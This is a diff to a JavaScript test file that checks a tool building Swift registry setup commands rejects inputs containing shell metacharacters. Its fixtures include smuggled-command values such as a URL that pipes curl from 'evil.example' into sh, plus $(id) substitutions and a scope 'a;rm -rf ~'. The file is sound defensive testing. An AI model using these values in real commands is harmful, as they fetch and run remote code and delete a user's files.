@@ -79,6 +79,13 @@ test("setup-instructions 는 프로젝트 종류에 맞는 명령을 안내하�
   assert.ok(xcodeCommands.includes("swiftregistry setup xcode --url https://registry.example.com") && xcodeCommands.includes("xcodebuild -resolvePackageDependencies"));
   assert.ok(!xcodeCommands.some((command) => command.includes("login")));
   assert.equal((await call(tools, "setup-instructions", { projectKind: "swiftPackage", registryURL: "https://u:p@registry.example.com" })).failed, true);
+  // URL 은 명령 줄에 그대로 들어간다 — URL 로는 유효해도 셸이 해석하는 문자가 있으면 거부한다.
+  for (const registryURL of ["https://registry.example.com/;curl${IFS}evil.example|sh", "https://registry.example.com/$(id)", "https://registry.example.com/`id`",
+    "https://registry.example.com/&&id", "https://registry.example.com/'x'", 'https://registry.example.com/"x"', "https://registry.example.com/>out", "https://registry.example.com/a(b)", "https://registry.example.com/~", "https://registry.example.com/*", "https://registry.example.com/a!b", "https://registry.example.com/%24(id)"]) {
+    const result = await call(tools, "setup-instructions", { projectKind: "swiftPackage", registryURL });
+    assert.equal(result.failed, true, registryURL);
+  }
+  assert.equal((await call(tools, "setup-instructions", { projectKind: "swiftPackage", registryURL: "https://registry.example.com:8443/api/v1_2-x" })).failed, false);
   // 스코프는 명령 줄에 그대로 들어간다 — 셸이 해석할 문자가 든 값은 문법 검사에서 걸린다.
   assert.equal((await call(tools, "setup-instructions", { projectKind: "swiftPackage", registryURL: "https://registry.example.com", scope: "a;rm -rf ~" })).failed, true);
 });
